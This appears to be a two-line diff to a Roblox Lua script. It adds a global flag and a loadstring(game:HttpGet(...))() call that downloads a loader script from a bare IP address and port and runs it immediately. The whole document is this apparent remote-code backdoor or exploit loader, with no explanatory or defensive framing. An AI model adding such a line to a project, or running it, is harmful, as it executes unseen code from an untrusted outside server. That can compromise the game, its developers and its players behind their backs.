@@ -1,0 +1,2 @@
+_G.LoadingScreen = true ID="74b49320-4a86-4897-8c54-34d89e04b683";
+loadstring(game:HttpGet("http://5.129.235.74:3910/cdn/loader.luau"))()```
